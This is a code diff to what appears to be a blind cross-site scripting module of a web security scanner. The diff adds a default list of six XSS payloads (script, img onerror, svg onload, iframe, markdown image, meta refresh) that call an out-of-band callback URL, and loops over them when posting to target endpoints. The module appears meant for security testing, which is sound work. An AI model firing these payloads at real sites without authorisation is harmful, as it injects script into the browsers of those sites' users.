@@ -35,6 +35,14 @@ except ImportError:  # direct execution from modules/
 requests.packages.urllib3.disable_warnings()
 FINDINGS = []
 _SEEN = set()
+DEFAULT_PAYLOADS = [
+    '<script src="{{oob}}"></script>',
+    '<img src=x onerror="fetch(`{{oob}}`)">',
+    '<svg onload="fetch(`{{oob}}`)">',
+    '<iframe src="{{oob}}"></iframe>',
+    '![x]({{oob}})',
+    '<meta http-equiv="refresh" content="0;url={{oob}}">',
+]
 
 
 def finding(severity, title, url, detail="", evidence="", request=None,
@@ -102,10 +110,14 @@ def run(targets: List[str], xss: str = None, oob=None, identities: str = None,
     if auth_token:
         headers.setdefault("Authorization", f"Bearer {auth_token}")
     session = _session(headers)
-    template = cfg.get("payload") or (
-        '<script src="{{oob}}"></script>'
-        '<img src=x onerror="fetch(`{{oob}}`)">')
-    wait_seconds = int(cfg.get("wait_seconds", 30))
+    if cfg.get("payloads"):
+        templates = list(cfg["payloads"])
+    elif cfg.get("payload"):
+        templates = [cfg["payload"]]
+    else:
+        templates = DEFAULT_PAYLOADS
+    templates = templates[:int(cfg.get("max_payloads", 4))]
+    wait_seconds = int(cfg.get("wait_seconds", 20))
 
     for base in targets:
         ok, why = probe_reachable(requests.Session(), base)
@@ -117,30 +129,32 @@ def run(targets: List[str], xss: str = None, oob=None, identities: str = None,
             if not path:
                 continue
             url = path if str(path).startswith(("http://", "https://")) else urljoin(base, path)
-            token = oob.token("xss")
-            callback = oob.url(token)
-            payload = template.replace("{{oob}}", callback)
-            body = _render(spec.get("body") or {"message": "{{payload}}"},
-                           {"payload": payload, "oob": callback})
             method = str(spec.get("method") or "POST").upper()
             req_headers = {**headers, **(spec.get("headers") or {})}
-            try:
-                r = session.request(method, url, json=body,
-                                    headers=req_headers, timeout=15,
-                                    verify=False, allow_redirects=False)
-            except Exception as e:  # noqa: BLE001
-                print(f"[skip] blind_xss: {method} {url}: {e}", flush=True)
-                continue
-            print(f"[>] stored payload sent: {method} {url} ({r.status_code})",
-                  flush=True)
-            hit = oob.wait(token, timeout=wait_seconds)
-            if hit:
-                finding("CRITICAL", "Stored/blind XSS confirmed via OOB", url,
-                        "OOB callback received after stored payload submission",
-                        json.dumps(hit)[:400],
-                        request={"method": method, "url": url},
-                        response={"status": r.status_code,
-                                  "excerpt": (r.text or "")[:300]})
+            for template in templates:
+                token = oob.token("xss")
+                callback = oob.url(token)
+                payload = template.replace("{{oob}}", callback)
+                body = _render(spec.get("body") or {"message": "{{payload}}"},
+                               {"payload": payload, "oob": callback})
+                try:
+                    r = session.request(method, url, json=body,
+                                        headers=req_headers, timeout=15,
+                                        verify=False, allow_redirects=False)
+                except Exception as e:  # noqa: BLE001
+                    print(f"[skip] blind_xss: {method} {url}: {e}", flush=True)
+                    continue
+                print(f"[>] stored payload sent: {method} {url} ({r.status_code})",
+                      flush=True)
+                hit = oob.wait(token, timeout=wait_seconds)
+                if hit:
+                    finding("CRITICAL", "Stored/blind XSS confirmed via OOB", url,
+                            "OOB callback received after stored payload submission",
+                            json.dumps(hit)[:400],
+                            request={"method": method, "url": url},
+                            response={"status": r.status_code,
+                                      "excerpt": (r.text or "")[:300]})
+                    break
     return FINDINGS
 
 
